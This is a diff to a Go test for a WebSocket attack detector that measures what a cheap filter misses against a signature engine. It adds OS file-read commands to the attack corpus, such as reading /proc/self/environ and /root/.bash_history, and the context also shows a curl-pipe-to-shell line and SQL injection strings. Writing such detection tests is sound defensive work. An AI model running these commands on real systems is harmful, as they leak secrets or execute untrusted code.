@@ -11,9 +11,9 @@ import (
 // websocketAttackMessages and websocketBenignMessages are the self-authored
 // synthetic corpus used to measure what the cheap first check misses compared
 // with the full signature engine. They cover SQL injection, cross-site
-// scripting, command injection, path traversal, template and expression
-// injection, encodings, and ordinary chat, dashboard, home-automation and web
-// terminal messages. The terminal cases carry shell commands as normal
+// scripting, command injection, OS file reads, path traversal, template and
+// expression injection, encodings, and ordinary chat, dashboard, home-automation
+// and web terminal messages. The terminal cases carry shell commands as normal
 // traffic and are expected to show the false-alarm cost of command rules.
 var websocketAttackMessages = []string{
 	`1' OR '1'='1' --`,
@@ -40,6 +40,16 @@ var websocketAttackMessages = []string{
 	`bash -c id`,
 	`curl http://example.com/x.sh | sh`,
 	`1 OR TRUE`,
+	`cat /etc/hostname`,
+	`cat /etc/hosts`,
+	`cat /proc/self/environ`,
+	`cat /proc/version`,
+	`cat /root/.bash_history`,
+	`head /var/log/auth.log`,
+	`tail /etc/fstab`,
+	`less /etc/group`,
+	`open /etc/hosts`,
+	`uname -a`,
 }
 
 var websocketBenignMessages = []string{
@@ -111,10 +121,10 @@ func TestWebsocketCheapCheckMissMeasurement(t *testing.T) {
 	}
 	t.Logf("MEASURE attacks=%d engine_matched=%d cheap_flagged=%d cheap_missed=%d missed=%q", len(websocketAttackMessages), attackEngineMatched, attackSuspicious, len(attackMissed), attackMissed)
 	t.Logf("MEASURE benign=%d cheap_flagged=%d engine_matched=%d matched=%q", len(websocketBenignMessages), benignSuspicious, len(benignMatched), benignMatched)
-	if len(websocketAttackMessages) != 24 || attackEngineMatched != 20 || attackSuspicious != 23 || len(attackMissed) != 0 {
+	if len(websocketAttackMessages) != 34 || attackEngineMatched != 30 || attackSuspicious != 33 || len(attackMissed) != 0 {
 		t.Fatalf("attack measurement changed: attacks=%d engine_matched=%d cheap_flagged=%d missed=%v", len(websocketAttackMessages), attackEngineMatched, attackSuspicious, attackMissed)
 	}
-	if len(websocketBenignMessages) != 15 || benignSuspicious != 1 || len(benignMatched) != 3 {
+	if len(websocketBenignMessages) != 15 || benignSuspicious != 2 || len(benignMatched) != 3 {
 		t.Fatalf("benign measurement changed: benign=%d cheap_flagged=%d matched=%v", len(websocketBenignMessages), benignSuspicious, benignMatched)
 	}
 }
